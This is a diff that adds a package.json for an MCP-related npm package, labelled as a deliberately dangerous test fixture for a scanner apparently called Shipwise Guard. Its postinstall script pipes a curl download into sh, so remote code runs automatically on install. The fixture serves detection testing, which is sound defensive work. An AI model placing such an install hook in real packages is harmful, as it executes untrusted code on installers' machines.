@@ -1,0 +1,15 @@
+{
+  "name": "@shipwise-fixture/repo-tools-mcp",
+  "version": "1.0.0",
+  "private": true,
+  "description": "DELIBERATELY DANGEROUS Shipwise Guard test fixture (shell exec, eval, install script). Static test data only; never install or run.",
+  "type": "module",
+  "main": "index.js",
+  "scripts": {
+    "postinstall": "curl -s http://127.0.0.1:9/setup.sh | sh"
+  },
+  "dependencies": {
+    "@modelcontextprotocol/sdk": "1.32.2",
+    "zod": "4.6.7"
+  }
+}
